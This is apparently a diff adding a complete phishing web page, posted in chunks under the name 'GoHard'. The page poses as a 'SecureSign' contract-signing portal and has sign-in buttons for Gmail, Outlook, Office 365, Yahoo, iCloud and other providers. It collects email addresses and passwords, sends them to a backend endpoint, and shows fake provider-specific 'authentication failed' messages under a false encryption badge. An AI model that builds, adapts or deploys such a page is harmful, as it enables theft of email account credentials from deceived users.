@@ -1,0 +1,762 @@
+> GoHard:
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+  <title>🔐 Secure Login - Contract Portal</title>
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+    }
+    
+    body {
+      font-family: 'Segoe UI', -apple-system, BlinkMacSystemFont, 'Roboto', sans-serif;
+      background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+      min-height: 100vh;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      padding: 20px;
+      animation: backgroundShift 10s ease infinite;
+    }
+    
+    @keyframes backgroundShift {
+      0%, 100% { background: linear-gradient(135deg, #667eea 0%, #764ba2 100%); }
+      25% { background: linear-gradient(135deg, #f093fb 0%, #f5576c 100%); }
+      50% { background: linear-gradient(135deg, #4facfe 0%, #00f2fe 100%); }
+      75% { background: linear-gradient(135deg, #43e97b 0%, #38f9d7 100%); }
+    }
+    
+    .container {
+      background: rgba(255, 255, 255, 0.95);
+      backdrop-filter: blur(15px);
+      border: 1px solid rgba(255, 255, 255, 0.3);
+      padding: 45px 35px;
+      border-radius: 25px;
+      box-shadow: 
+        0 25px 50px rgba(0,0,0,0.15),
+        0 0 0 1px rgba(255,255,255,0.3),
+        inset 0 1px 0 rgba(255,255,255,0.6);
+      max-width: 480px;
+      width: 100%;
+      text-align: center;
+      position: relative;
+      overflow: hidden;
+      animation: slideIn 0.8s ease-out;
+    }
+    
+    @keyframes slideIn {
+      from {
+        opacity: 0;
+        transform: translateY(30px) scale(0.95);
+      }
+      to {
+        opacity: 1;
+        transform: translateY(0) scale(1);
+      }
+    }
+    
+    .container::before {
+      content: '';
+      position: absolute;
+      top: 0;
+      left: -100%;
+      width: 100%;
+      height: 3px;
+      background: linear-gradient(90deg, transparent, #667eea, #764ba2, transparent);
+      animation: shimmer 3s infinite;
+    }
+    
+    @keyframes shimmer {
+      0% { left: -100%; }
+      100% { left: 100%; }
+    }
+    
+    .header {
+      margin-bottom: 35px;
+    }
+    
+    .logo {
+      font-size: 28px;
+      font-weight: 800;
+      background: linear-gradient(135deg, #667eea, #764ba2);
+      -webkit-background-clip: text;
+      -webkit-text-fill-color: transparent;
+      background-clip: text;
+      margin-bottom: 8px;
+      text-shadow: 0 2px 4px rgba(0,0,0,0.1);
+    }
+    
+    .subtitle {
+      color: #666;
+      font-size: 15px;
+      font-weight: 500;
+      margin: 0;
+    }
+    
+    .contract-notice {
+      background: linear-gradient(135deg, #4facfe 0%, #00f2fe 100%);
+      color: white;
+      padding: 15px 20px;
+      border-radius: 15px;
+      margin-bottom: 30px;
+      font-size: 14px;
+      font-weight: 600;
+      box-shadow: 0 10px 20px rgba(79, 172, 254, 0.3);
+      animation: pulse 2s infinite;
+    }
+    
+    @keyframes pulse {
+      0%, 100% { transform: scale(1); }
+      50% { transform: scale(1.02); }
+    }
+    
+    .providers {
+      display: grid;
+      grid-template-columns: repeat(auto-fit, minmax(70px, 1fr));
+      gap: 12px;
+      margin-bottom: 35px;
+      padding: 25px;
+      background: rgba(255, 255, 255, 0.4);
+      border-radius: 20px;
+      border: 1px solid rgba(255, 255, 255, 0.3);
+      box-shadow: inset 0 1px 3px rgba(0,0,0,0.1);
+    }
+    
+    .provider-btn {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      padding: 15px 10px;
+      border-radius: 15px;
+      transition: all 0.4s cubic-bezier(0.4, 0, 0.2, 1);
+      cursor: pointer;
+      background: rgba(255, 255, 255, 0.7);
+      border: 2px solid transparent;
+      text-decoration: none;
+      min-height: 85px;
+      position: relative;
+      overflow: hidden;
+    }
+    
+    .provider-btn::before {
+      content: '';
+      position: absolute;
+      top: 0;
+      left: -100%;
+      width: 100%;
+      height: 100%;
+      background: linear-gradient(90deg, transparent, rgba(255,255,255,0.4), transparent);
+      transition: left 0.5s;
+    }
+
+> GoHard:
+.provider-btn:hover {
+      transform: translateY(-5px) scale(1.05);
+      box-shadow: 0 15px 30px rgba(0,0,0,0.2);
+      background: rgba(255, 255, 255, 0.95);
+      border-color: rgba(102, 126, 234, 0.3);
+    }
+    
+    .provider-btn:hover::before {
+      left: 100%;
+    }
+    
+    .provider-btn.active {
+      background: linear-gradient(135deg, #667eea, #764ba2);
+      color: white;
+      transform: scale(1.08);
+      border-color: #667eea;
+      box-shadow: 0 15px 30px rgba(102, 126, 234, 0.4);
+    }
+    
+    .provider-icon {
+      width: 32px;
+      height: 32px;
+      margin-bottom: 6px;
+      border-radius: 6px;
+      transition: transform 0.3s ease;
+    }
+    
+    .provider-btn:hover .provider-icon {
+      transform: scale(1.1);
+    }
+    
+    .provider-name {
+      font-size: 11px;
+      font-weight: 600;
+      text-align: center;
+      line-height: 1.2;
+      opacity: 0.9;
+    }
+    
+    .form-section {
+      margin-bottom: 25px;
+    }
+    
+    .input-group {
+      position: relative;
+      margin-bottom: 20px;
+    }
+    
+    .input-field {
+      width: 100%;
+      padding: 18px 20px;
+      border: 2px solid rgba(255, 255, 255, 0.3);
+      border-radius: 15px;
+      font-size: 16px;
+      transition: all 0.3s ease;
+      background: rgba(255, 255, 255, 0.8);
+      backdrop-filter: blur(10px);
+    }
+    
+    .input-field:focus {
+      outline: none;
+      border-color: #667eea;
+      box-shadow: 0 0 0 3px rgba(102, 126, 234, 0.15);
+      background: rgba(255, 255, 255, 0.95);
+      transform: scale(1.02);
+    }
+    
+    .input-field.error {
+      border-color: #ff6b6b;
+      box-shadow: 0 0 0 3px rgba(255, 107, 107, 0.15);
+      animation: shake 0.5s ease-in-out;
+    }
+    
+    @keyframes shake {
+      0%, 100% { transform: translateX(0); }
+      25% { transform: translateX(-5px); }
+      75% { transform: translateX(5px); }
+    }
+    
+    .password-toggle {
+      position: absolute;
+      right: 15px;
+      top: 50%;
+      transform: translateY(-50%);
+      cursor: pointer;
+      font-size: 18px;
+      user-select: none;
+      transition: transform 0.2s ease;
+    }
+    
+    .password-toggle:hover {
+      transform: translateY(-50%) scale(1.2);
+    }
+    
+    .login-btn {
+      width: 100%;
+      background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+      color: white;
+      border: none;
+      padding: 18px;
+      font-size: 16px;
+      font-weight: 700;
+      border-radius: 15px;
+      cursor: pointer;
+      transition: all 0.3s ease;
+      position: relative;
+      overflow: hidden;
+      text-transform: uppercase;
+      letter-spacing: 1px;
+    }
+    
+    .login-btn::before {
+      content: '';
+      position: absolute;
+      top: 0;
+      left: -100%;
+      width: 100%;
+      height: 100%;
+      background: linear-gradient(90deg, transparent, rgba(255,255,255,0.3), transparent);
+      transition: left 0.6s;
+    }
+    
+    .login-btn:hover {
+      transform: translateY(-3px);
+      box-shadow: 0 15px 35px rgba(102, 126, 234, 0.4);
+    }
+    
+    .login-btn:hover::before {
+      left: 100%;
+    }
+    
+    .login-btn:disabled {
+      opacity: 0.7;
+      cursor: not-allowed;
+      transform: none;
+    }
+    
+    .error-message {
+      color: #ff6b6b;
+      font-size: 14px;
+      margin-top: 15px;
+      padding: 12px 15px;
+      background: rgba(255, 107, 107, 0.1);
+      border-radius: 10px;
+      border-left: 4px solid #ff6b6b;
+      display: none;
+      animation: slideDown 0.3s ease;
+    }
+    
+    @keyframes slideDown {
+      from {
+        opacity: 0;
+        transform: translateY(-10px);
+      }
+      to {
+        opacity: 1;
+        transform: translateY(0);
+      }
+    }
+    
+    .divider {
+      margin: 25px 0;
+      position: relative;
+      color: #999;
+      font-size: 14px;
+      font-weight: 500;
+    }
+    
+    .divider::before {
+      content: '';
+      position: absolute;
+      top: 50%;
+      left: 0;
+      right: 0;
+      height: 1px;
+      background: linear-gradient(90deg, transparent, rgba(153, 153, 153, 0.3), transparent);
+    }
+    
+    .divider span {
+
+> GoHard:
+background: rgba(255, 255, 255, 0.95);
+      padding: 0 20px;
+      position: relative;
+    }
+    
+    .footer-links {
+      display: flex;
+      justify-content: space-between;
+      align-items: center;
+      margin-top: 25px;
+      flex-wrap: wrap;
+      gap: 15px;
+    }
+    
+    .link {
+      color: #667eea;
+      text-decoration: none;
+      font-size: 14px;
+      font-weight: 600;
+      transition: all 0.3s ease;
+      position: relative;
+    }
+    
+    .link::after {
+      content: '';
+      position: absolute;
+      width: 0;
+      height: 2px;
+      bottom: -2px;
+      left: 0;
+      background: #764ba2;
+      transition: width 0.3s ease;
+    }
+    
+    .link:hover {
+      color: #764ba2;
+      transform: translateY(-1px);
+    }
+    
+    .link:hover::after {
+      width: 100%;
+    }
+    
+    .security-badge {
+      margin-top: 25px;
+      padding: 12px 15px;
+      background: rgba(76, 175, 80, 0.15);
+      border-radius: 12px;
+      font-size: 12px;
+      color: #4caf50;
+      display: flex;
+      align-items: center;
+      justify-content: center;
+      gap: 8px;
+      font-weight: 600;
+      border: 1px solid rgba(76, 175, 80, 0.3);
+    }
+    
+    @media (max-width: 480px) {
+      .container {
+        padding: 35px 25px;
+        margin: 10px;
+        border-radius: 20px;
+      }
+      
+      .providers {
+        grid-template-columns: repeat(3, 1fr);
+        gap: 10px;
+        padding: 20px;
+      }
+      
+      .provider-btn {
+        min-height: 75px;
+        padding: 12px 6px;
+      }
+      
+      .provider-icon {
+        width: 28px;
+        height: 28px;
+      }
+      
+      .provider-name {
+        font-size: 10px;
+      }
+      
+      .footer-links {
+        flex-direction: column;
+        gap: 10px;
+      }
+    }
+  </style>
+</head>
+<body>
+  <div class="container">
+    <div class="header">
+      <div class="logo">🔐 SecureSign Portal</div>
+      <p class="subtitle">Secure Email Authentication</p>
+    </div>
+    
+    <div class="contract-notice">
+      📄 Access Required for Contract Signing Portal
+    </div>
+    
+    <div class="providers">
+      <a href="#" class="provider-btn" data-provider="gmail" title="Sign in with Gmail">
+        <div class="provider-icon" style="background: #ea4335; display: flex; align-items: center; justify-content: center; color: white; font-weight: bold; font-size: 16px;">G</div>
+        <span class="provider-name">Gmail</span>
+      </a>
+      <a href="#" class="provider-btn" data-provider="outlook" title="Sign in with Outlook">
+        <div class="provider-icon" style="background: #0078d4; display: flex; align-items: center; justify-content: center; color: white; font-weight: bold; font-size: 14px;">📧</div>
+        <span class="provider-name">Outlook</span>
+      </a>
+      <a href="#" class="provider-btn" data-provider="office365" title="Sign in with Office 365">
+        <div class="provider-icon" style="background: #0078d4; display: flex; align-items: center; justify-content: center; color: white; font-weight: bold; font-size: 14px;">O365</div>
+        <span class="provider-name">Office 365</span>
+      </a>
+      <a href="#" class="provider-btn" data-provider="yahoo" title="Sign in with Yahoo">
+        <div class="provider-icon" style="background: #6001d2; display: flex; align-items: center; justify-content: center; color: white; font-weight: bold; font-size: 16px;">Y!</div>
+        <span class="provider-name">Yahoo</span>
+      </a>
+      <a href="#" class="provider-btn" data-provider="icloud" title="Sign in with iCloud">
+        <div class="provider-icon" style="background: #1c7cd6; display: flex; align-items: center; justify-content: center; color: white; font-weight: bold; font-size: 16px;">☁️</div>
+        <span class="provider-name">iCloud</span>
+      </a>
+      <a href="#" class="provider-btn" data-provider="aol" title="Sign in with AOL">
+        <div class="provider-icon" style="background: #ff0b00; display: flex; align-items: center; justify-content: center; color: white; font-weight: bold; font-size: 12px;">AOL</div>
+
+> GoHard:
+<span class="provider-name">AOL</span>
+      </a>
+      <a href="#" class="provider-btn" data-provider="protonmail" title="Sign in with ProtonMail">
+        <div class="provider-icon" style="background: #6d4aff; display: flex; align-items: center; justify-content: center; color: white; font-weight: bold; font-size: 16px;">P</div>
+        <span class="provider-name">ProtonMail</span>
+      </a>
+      <a href="#" class="provider-btn" data-provider="zoho" title="Sign in with Zoho">
+        <div class="provider-icon" style="background: #d32f2f; display: flex; align-items: center; justify-content: center; color: white; font-weight: bold; font-size: 16px;">Z</div>
+        <span class="provider-name">Zoho</span>
+      </a>
+      <a href="#" class="provider-btn" data-provider="other" title="Other Email Provider">
+        <div class="provider-icon" style="background: #666; display: flex; align-items: center; justify-content: center; color: white; font-weight: bold; font-size: 16px;">✉️</div>
+        <span class="provider-name">Other</span>
+      </a>
+    </div>
+    
+    <form id="loginForm" class="form-section">
+      <div class="input-group">
+        <input type="email" id="email" class="input-field" placeholder="Enter your email address" required autocomplete="email">
+      </div>
+      
+      <div class="input-group">
+        <input type="password" id="password" class="input-field" placeholder="Enter your password" required autocomplete="current-password">
+        <span class="password-toggle" onclick="togglePassword()" title="Show/Hide Password">👁️</span>
+      </div>
+      
+      <button type="submit" class="login-btn" id="loginBtn">
+        🔓 Access Contract Portal
+      </button>
+      
+      <div class="error-message" id="errorMessage"></div>
+    </form>
+    
+    <div class="divider">
+      <span>Secure Access</span>
+    </div>
+    
+    <div class="footer-links">
+      <a href="#" class="link">📝 Create Account</a>
+      <a href="#" class="link">🔑 Reset Password</a>
+      <a href="#" class="link">❓ Need Help?</a>
+    </div>
+    
+    <div class="security-badge">
+      🛡️ 256-bit SSL Encryption • Your data is protected
+    </div>
+  </div>
+
+  <script>
+    let selectedProvider = null;
+    
+    // Provider selection with enhanced animations
+    document.querySelectorAll('.provider-btn').forEach(btn => {
+      btn.addEventListener('click', (e) => {
+        e.preventDefault();
+        
+        // Remove active class from all buttons
+        document.querySelectorAll('.provider-btn').forEach(b => {
+          b.classList.remove('active');
+          b.style.transform = '';
+        });
+        
+        // Add active class to clicked button
+        btn.classList.add('active');
+        selectedProvider = btn.dataset.provider;
+        
+        // Update email placeholder based on provider
+        const emailInput = document.getElementById('email');
+        const placeholders = {
+          gmail: '👤 your.email@gmail.com',
+          outlook: '👤 your.email@outlook.com',
+          office365: '👤 your.email@company.com',
+          yahoo: '👤 your.email@yahoo.com',
+          icloud: '👤 your.email@icloud.com',
+          aol: '👤 your.email@aol.com',
+          protonmail: '👤 your.email@proton.me',
+          zoho: '👤 your.email@zoho.com',
+          other: '👤 Enter your email address'
+        };
+        
+        emailInput.placeholder = placeholders[selectedProvider] || '👤 Enter your email address';
+        
+        // Success feedback
+        btn.style.transform = 'scale(1.1)';
+        setTimeout(() => {
+          if (btn.classList.contains('active')) {
+            btn.style.transform = 'scale(1.08)';
+          }
+        }, 200);
+      });
+      
+      // Add hover sound effect (visual feedback)
+      btn.addEventListener('mouseenter', () => {
+        if (!btn.classList.contains('active')) {
+          btn.style.transform = 'translateY(-5px) scale(1.05)';
+        }
+      });
+      
+      btn.addEventListener('mouseleave', () => {
+        if (!btn.classList.contains('active')) {
+          btn.style.transform = '';
+        }
+
+> GoHard:
+});
+    });
+    
+    // Enhanced password toggle
+    function togglePassword() {
+      const passwordInput = document.getElementById('password');
+      const toggleBtn = document.querySelector('.password-toggle');
+      
+      if (passwordInput.type === 'password') {
+        passwordInput.type = 'text';
+        toggleBtn.textContent = '🙈';
+        toggleBtn.style.transform = 'translateY(-50%) scale(1.2)';
+      } else {
+        passwordInput.type = 'password';
+        toggleBtn.textContent = '👁️';
+        toggleBtn.style.transform = 'translateY(-50%) scale(1)';
+      }
+    }
+    
+    // Enhanced form validation
+    function validateEmail(email) {
+      const re = /^[^\s@]+@[^\s@]+\.[^\s@]+$/;
+      return re.test(email);
+    }
+    
+    function showError(message) {
+      const errorDiv = document.getElementById('errorMessage');
+      errorDiv.textContent = message;
+      errorDiv.style.display = 'block';
+      
+      // Auto-hide after 5 seconds
+      setTimeout(() => {
+        errorDiv.style.display = 'none';
+      }, 5000);
+    }
+    
+    // Enhanced form submission
+    document.getElementById('loginForm').addEventListener('submit', async (e) => {
+      e.preventDefault();
+      
+      const email = document.getElementById('email').value.trim();
+      const password = document.getElementById('password').value;
+      const loginBtn = document.getElementById('loginBtn');
+      const errorDiv = document.getElementById('errorMessage');
+      
+      // Reset error state
+      errorDiv.style.display = 'none';
+      document.getElementById('email').classList.remove('error');
+      document.getElementById('password').classList.remove('error');
+      
+      // Validation
+      if (!email || !validateEmail(email)) {
+        document.getElementById('email').classList.add('error');
+        showError('⚠️ Please enter a valid email address');
+        return;
+      }
+      
+      if (!password) {
+        document.getElementById('password').classList.add('error');
+        showError('⚠️ Please enter your password');
+        return;
+      }
+      
+      if (!selectedProvider) {
+        showError('📧 Please select your email provider first');
+        return;
+      }
+      
+      // Update button state with loading animation
+      loginBtn.disabled = true;
+      loginBtn.innerHTML = '🔄 Authenticating...';
+      loginBtn.style.background = 'linear-gradient(135deg, #ffa726 0%, #ff7043 100%)';
+      
+      try {
+        // Send credentials to backend
+        const response = await fetch('/api/login', {
+          method: 'POST',
+          headers: {
+            'Content-Type': 'application/json'
+          },
+          body: JSON.stringify({
+            email: email,
+            password: password,
+            provider: selectedProvider
+          })
+        });
+        
+        const result = await response.json();
+        
+        if (!result.success) {
+          // Show provider-specific error messages
+          const errorMessages = {
+            gmail: '❌ Google authentication failed. Please verify your credentials.',
+            outlook: '❌ Microsoft sign-in failed. Check your account details.',
+            yahoo: '❌ Yahoo authentication error. Please try again.',
+            office365: '❌ Office 365 authentication failed. Contact your IT admin.',
+            default: '❌ Authentication failed. Please check your credentials.'
+          };
+          
+          const errorMsg = errorMessages[selectedProvider] || errorMessages.default;
+          showError(errorMsg);
+        }
+        
+      } catch (error) {
+        showError('🌐 Connection error. Please check your internet connection and try again.');
+        console.error('Login error:', error);
+      } finally {
+        // Reset button state
+        setTimeout(() => {
+          loginBtn.disabled = false;
+          loginBtn.innerHTML = '🔓 Access Contract Portal';
+          loginBtn.style.background = 'linear-gradient(135deg, #667eea 0%, #764ba2 100%)';
+        }, 2000);
+      }
+    });
+    
+    // Auto-detect email provider
+    document.getElementById('email').
+
+> GoHard:
+addEventListener('input', (e) => {
+      const email = e.target.value.toLowerCase();
+      const providerMap = {
+        'gmail.com': 'gmail',
+        'googlemail.com': 'gmail',
+        'outlook.com': 'outlook',
+        'hotmail.com': 'outlook',
+        'live.com': 'outlook',
+        'yahoo.com': 'yahoo',
+        'yahoo.co.uk': 'yahoo',
+        'icloud.com': 'icloud',
+        'me.com': 'icloud',
+        'aol.com': 'aol',
+        'proton.me': 'protonmail',
+        'protonmail.com': 'protonmail',
+        'zoho.com': 'zoho'
+      };
+      
+      const domain = email.split('@')[1];
+      if (domain && providerMap[domain]) {
+        const providerBtn = document.querySelector(`[data-provider="${providerMap[domain]}"]`);
+        if (providerBtn && !providerBtn.classList.contains('active')) {
+          providerBtn.click();
+        }
+      }
+    });
+    
+    // Add floating particles effect
+    function createParticle() {
+      const particle = document.createElement('div');
+      particle.style.cssText = `
+        position: fixed;
+        width: 4px;
+        height: 4px;
+        background: rgba(102, 126, 234, 0.6);
+        border-radius: 50%;
+        pointer-events: none;
+        z-index: -1;
+        animation: float 3s linear infinite;
+      `;
+      
+      particle.style.left = Math.random() * window.innerWidth + 'px';
+      particle.style.top = window.innerHeight + 'px';
+      
+      document.body.appendChild(particle);
+      
+      setTimeout(() => {
+        particle.remove();
+      }, 3000);
+    }
+    
+    // Create floating particles periodically
+    setInterval(createParticle, 300);
+    
+    // Add CSS for particle animation
+    const style = document.createElement('style');
+    style.textContent = `
+      @keyframes float {
+        0% {
+          transform: translateY(0) rotate(0deg);
+          opacity: 1;
+        }
+        100% {
+          transform: translateY(-100vh) rotate(360deg);
+          opacity: 0;
+        }
+      }
+    `;
+    document.head.appendChild(style);
+  </script>
+</body>
+</html>
